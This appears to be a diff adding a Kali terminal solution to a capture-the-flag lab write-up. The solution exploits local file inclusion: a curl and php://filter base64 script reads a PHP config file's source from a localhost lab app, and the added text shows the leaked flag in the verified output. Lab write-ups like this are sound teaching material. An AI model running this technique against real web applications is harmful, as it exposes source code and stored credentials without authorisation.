@@ -123,6 +123,36 @@ $db_pass = 'FLAG{php_filter_reads_source}';
 
 **Why it works:** `include` accepts stream wrappers, not just file paths. Appending `.php` doesn't stop wrappers: `resource=config` + `.php` = `resource=config.php`.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s16 -->
+_File: `challenges/web/scripts/lab/solves/s16_lfi.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 16 LFI from a Kali terminal: including config prints nothing (it runs); php://filter base64 returns the source.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5007/index.php
+echo "[*] page=config -> $(curl -s -G $U --data-urlencode 'page=config' | wc -c) bytes"
+curl -s -G $U --data-urlencode 'page=php://filter/convert.base64-encode/resource=config' | base64 -d | tee /tmp/wk/w16
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w16 | head -1)"
+```
+<!-- END demo-kali s16 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s16 -->
+```text
+$ bash solves/s16_lfi.sh
+[*] page=config -> 0 bytes
+<?php
+$db_pass = 'FLAG{php_filter_reads_source}';
+[+] FLAG: FLAG{php_filter_reads_source}
+```
+<!-- END demo-kali-output s16 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
